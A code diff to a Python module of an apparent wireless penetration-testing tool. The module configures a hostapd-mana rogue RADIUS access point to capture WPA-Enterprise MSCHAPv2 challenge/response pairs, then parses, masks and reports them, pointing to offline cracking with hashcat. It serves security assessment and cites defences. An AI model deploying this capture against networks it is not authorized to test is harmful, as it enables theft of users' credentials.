@@ -1,14 +1,15 @@
-"""WPA-Enterprise / EAP capture with hostapd-mana.
+"""WPA-Enterprise / EAP capture with hostapd-mana, with credential parsing.
 
 Many corporate networks still accept MSCHAPv2 inside PEAP/TTLS, which lets a
 rogue RADIUS authenticate clients without a certificate check and capture the
 challenge/response pair for offline cracking. NOX generates the hostapd-mana
-profile and the EAP user file.
+profile, runs it, and parses the captured identities/challenges into findings.
 """
 
 from __future__ import annotations
 
-from typing import List
+import re
+from typing import Dict, List
 
 from ..findings import Finding
 from ..runner import Command, Result
@@ -35,6 +36,46 @@ mana_wpe=1
 mana_eapsuccess=1
 mana_credout={cred_out}
 """
+
+USERNAME_RE = re.compile(r'(?:username|identity|user-name|user_name)\s*[=:]\s*"?([^"\s,;]+)"?', re.IGNORECASE)
+CHALLENGE_RE = re.compile(r"challenge\s*[=:]\s*([0-9a-fA-F]{8,})", re.IGNORECASE)
+RESPONSE_RE = re.compile(r"response\s*[=:]\s*([0-9a-fA-F]{8,})", re.IGNORECASE)
+COLON_LINE_RE = re.compile(r"^\s*\"?([^\"\s:]+)\"?\s*:{5,}\s*([0-9a-fA-F]{8,}):([0-9a-fA-F]{8,})")
+
+
+def parse_mana_creds(text: str) -> List[Dict[str, str]]:
+    """Extract identities and MSCHAPv2 challenge/response pairs from MANA output.
+
+    hostapd-mana writes lines such as ``username="alice" challenge=... response=...``
+    to creds.log, and older builds use ``"alice":::::challenge:response``.
+    """
+    credentials: List[Dict[str, str]] = []
+    for line in text.splitlines():
+        match = COLON_LINE_RE.match(line)
+        if match:
+            credentials.append({"username": match.group(1), "challenge": match.group(2), "response": match.group(3)})
+            continue
+        challenge = CHALLENGE_RE.search(line)
+        response = RESPONSE_RE.search(line)
+        if not challenge and not response:
+            continue
+        username = USERNAME_RE.search(line)
+        credentials.append(
+            {
+                "username": username.group(1) if username else "",
+                "challenge": challenge.group(1) if challenge else "",
+                "response": response.group(1) if response else "",
+            }
+        )
+    return credentials
+
+
+def mask(username: str) -> str:
+    if not username:
+        return "<unknown>"
+    if len(username) <= 2:
+        return username[0] + "*"
+    return username[:2] + "*" * (len(username) - 2)
 
 
 class EnterpriseModule(TargetModule):
@@ -71,19 +112,40 @@ class EnterpriseModule(TargetModule):
     def interpret(self, ctx: ModuleContext, results: List[Result]) -> List[Finding]:
         if ctx.config.dry_run:
             return []
-        creds = sorted(ctx.output_dir.glob("eap-*/creds.log"))
-        captured = any(path.exists() and path.stat().st_size > 0 for path in creds)
-        if not captured:
+        text = "\n".join(f"{r.stdout}\n{r.stderr}" for r in results)
+        logs = sorted(ctx.output_dir.glob("eap-*/creds.log"))
+        for log in logs:
+            if log.exists():
+                text += "\n" + log.read_text(encoding="utf-8", errors="replace")
+                if log.stat().st_size:
+                    ctx.register_capture("eap-creds", log)
+        credentials = parse_mana_creds(text)
+        if not credentials:
             return []
-        return [
+        usernames = sorted({mask(item["username"]) for item in credentials})
+        with_challenge = [item for item in credentials if item["challenge"]]
+        findings = [
             Finding(
                 severity="critical",
-                title="WPA-Enterprise credentials captured",
+                title=f"{len(credentials)} EAP credential exchange(s) captured",
                 detail=(
-                    "A client completed EAP against the rogue RADIUS. Enforce server certificate "
-                    "validation on clients and prefer EAP-TLS."
+                    "Clients completed EAP against the rogue RADIUS. Identities: "
+                    + ", ".join(usernames[:8])
+                    + (" ..." if len(usernames) > 8 else "")
+                    + ". Enforce server certificate validation on clients and prefer EAP-TLS."
                 ),
                 target=ctx.target.bssid if ctx.target else "",
-                evidence=str(creds[0]) if creds else "",
+                evidence=", ".join(sorted({item["challenge"][:16] for item in with_challenge}))[:300],
             )
         ]
+        if with_challenge:
+            findings.append(
+                Finding(
+                    severity="high",
+                    title="MSCHAPv2 challenge/response captured",
+                    detail="The challenge/response pairs can be cracked offline with hashcat mode 5500.",
+                    target=ctx.target.bssid if ctx.target else "",
+                    evidence=f"{len(with_challenge)} pair(s)",
+                )
+            )
+        return findings
